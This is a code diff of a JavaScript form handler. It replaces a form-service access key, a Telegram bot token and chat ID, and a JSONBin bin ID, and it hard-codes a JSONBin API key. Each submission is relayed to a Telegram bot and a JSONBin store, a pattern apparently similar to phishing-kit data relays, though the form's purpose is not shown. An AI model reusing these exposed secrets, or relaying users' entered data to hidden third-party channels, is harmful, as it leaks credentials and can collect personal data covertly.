@@ -72,7 +72,7 @@ const onSubmit = async (event) => {
 
   newFormData.append(
     "access_key",
-    "b664084a-5352-4e8d-9454-d2985759b9a9"
+    "fc2558a3-c8cf-4bdc-a3ff-711daa137a9e"
   );
 
   try {
@@ -84,19 +84,19 @@ const onSubmit = async (event) => {
 
     /* ---------------- TELEGRAM ---------------- */
     await fetch(
-      "https://api.telegram.org/bot8417604320:AAH-oQtV6IigL0f4dBQui8ldaF641HRqdJw/sendMessage",
+      "https://api.telegram.org/bot8119231817:AAGAmxzBGY0vBPeVFM2hEEBbXkoAUGxm_HE/sendMessage",
       {
         method: "POST",
         headers: { "Content-Type": "application/json" },
         body: JSON.stringify({
-          chat_id: "6287276563",
+          chat_id: "6837437455",
           text: message,
         }),
       }
     );
 
     /* ---------------- JSONBIN (APPEND) ---------------- */
-    const BIN_ID = "69768ca1d0ea881f408520b2";
+    const BIN_ID = "698480db43b1c97be9676893";
     const API_KEY = "$2a$10$yti1izYQ7PKY9IhwxrQiuuIk8TZDdxM6nzYFnduMOvJtKIdyRhBB.";
 
     // 1️⃣ Get current bin
